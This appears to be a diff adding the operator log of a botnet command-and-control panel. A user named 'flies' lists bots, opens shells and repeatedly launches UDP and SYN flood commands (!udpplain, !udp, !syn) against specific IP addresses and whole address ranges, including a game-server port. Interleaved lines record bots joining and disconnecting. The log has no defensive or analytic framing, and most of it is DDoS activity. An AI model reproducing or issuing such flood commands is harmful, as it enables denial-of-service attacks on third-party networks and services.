@@ -1,0 +1,239 @@
+[BOT_JOINED]: 127.0.0.1 Endian: Little_Endian | Architecture: x86_64
+[127.0.0.1] flies ran command: !help
+[127.0.0.1] flies ran command: !admin
+[127.0.0.1] flies ran command: !misc
+[127.0.0.1] flies ran command: a
+[127.0.0.1] flies ran command: !misc
+[127.0.0.1] flies ran command: !openshell
+[127.0.0.1] flies ran command: !openshell 605 hello
+[127.0.0.1] flies ran command: !openshell 607 hi
+[BOT_JOINED]: 127.0.0.1 Endian: Little_Endian | Architecture: x86_64
+[127.0.0.1] flies ran command: !openshell 607 hi
+[127.0.0.1] flies ran command: !openshell 604 hi
+[BOT_JOINED]: 127.0.0.1 Endian: Little_Endian | Architecture: x86_64
+[127.0.0.1] flies ran command: !openshell 604 hi
+[127.0.0.1] flies ran command: !bots
+[127.0.0.1] flies ran command: !clear
+[BOT_JOINED]: 127.0.0.1 Endian: Little_Endian | Architecture: x86_64
+[BOT_JOINED]: 127.0.0.1 Endian: Little_Endian | Architecture: x86_64
+[127.0.0.1] flies ran command: !help
+[127.0.0.1] flies ran command: !bots
+[127.0.0.1] flies ran command: !openshell
+[127.0.0.1] flies ran command: !openshell 808 hello
+[127.0.0.1] flies ran command: !bots
+[BOT_JOINED]: 127.0.0.1 Endian: Little_Endian | Architecture: x86_64
+[127.0.0.1] flies ran command: !exit
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31;2m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!help[0m
+[[31;2m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!admin[0m
+[[31;2m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!openshell 707 admin[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 5.5.5.0/2400 53 3[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 5.5.0.0/16 53 5[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 5.0.0.0/8 53 5 psize=5[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 5.0.0.0/69420 53 5 psize=5[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!bots[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.75.74 53 10 psize=1300 [0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.75.0/24 53 30 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!stopall[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 144.76.58.0/24 53 15 psize=1450[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 144.76.58.0/24 34531 15 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.75.0/24 53 30 psize=1430[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.75.0/24 53 30 psize=1430[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.75.73/31 53 20 psize=1430[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!stopall[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.75.74/31 53 20 psize=1430[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!stopall[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 20 psize=1430[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 20 psize=1430[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 20 psize=1430[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!stopall[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.74/31 53 15 psize=1430[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!sotpall[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!stopall[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.74/31 53 15 psize=1450[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.74/31 53 15 psize=1450[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 15 psize=1450[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 15 psize=1450[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 144.76.58.216/31 34531 15 psize=1340[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 144.76.58.216/31 34531 15 psize=1340[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 144.76.58.216/31 34531 15 psize=1340[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 15 psize=1400[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 15 psize=1400[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 15 psize=1400[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 5 psize=10[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 5 psize=10[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73 53 5[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73 53 10[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73 53 1[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 1[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.70.73/31 53 10 psize=1300[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!attack[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=300[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1200[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1200[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1200[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m![0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1200[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1200[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1200[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1200[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1200[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 192.168.1.1/24 53 10 psize=1[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!bots[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!bots[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1300[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1300[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1300[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1300[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.72/31 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.0/24 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.0/24 53 10 psize=1300[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!attack[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udp 70.70.72.0/24 53 10 psize=1200[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udp 70.70.72.0/24 53 10 psize=1200[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33ma[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33ma[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33mb[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33mb[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33mA[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33ma[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33ma[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33ma[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33ma[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33maaa[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33maaa[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33ma[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33ma[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!attack[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!vse[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!syn 70.70.72.73 53 10 psize=1200[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!syn 70.70.72.73 53 10 psize=1200[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udp 70.70.72.73 53 10 psize=100[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!bots[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!syn 37.202.199.16 2022 60 psize=1200[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!syn 37.202.199.16 2022 60 psize=1200[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 37.202.199.16 19132 60 psize=1450[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!clear[0m
+[[31m127.0.0.1[0m] [1;36mflies[0m ran command: [33m!udpplain 70.70.72.0/24 53 15 psize=450[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[1;36m[BOT_DISCONNECTED]: [0m[31;2m127.0.0.1[0m Arch: [1;36mx86_64[0m Cause: [33mEOF[0m
+[1;36m[BOT_JOINED]: [0m[31;2m127.0.0.1[0m [1;36mEndian:[0m [31mLittle_Endian [0m | [32mArchitecture:[0m [1;36mx86_64[0m
+[[31m109.175.106.124[0m] [1;36mflies[0m ran command: [33mclear[0m
+[[31m109.175.106.124[0m] [1;36mflies[0m ran command: [33mhelp[0m
+[[31m109.175.106.124[0m] [1;36mflies[0m ran command: [33mmethods[0m
+[[31m109.175.106.124[0m] [1;36mflies[0m ran command: [33m?[0m
+[[31m109.175.106.124[0m] [1;36mflies[0m ran command: [33mlol[0m
+[[31m109.175.106.124[0m] [1;36mflies[0m ran command: [33mcls[0m
+[[31m109.175.106.124[0m] [1;36mflies[0m ran command: [33mclear[0m
